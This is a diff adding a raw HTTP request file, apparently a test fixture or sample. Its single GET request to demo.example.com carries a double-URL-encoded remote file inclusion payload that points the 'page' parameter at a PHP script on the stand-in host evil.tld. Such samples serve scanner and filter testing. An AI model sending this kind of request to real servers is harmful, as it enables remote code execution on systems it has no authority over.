@@ -1,0 +1,4 @@
+GET /a?page=module%253Dhttps%253A%252F%252Fevil.tld%252Fm.php HTTP/1.1
+Host: demo.example.com
+Connection: close
+
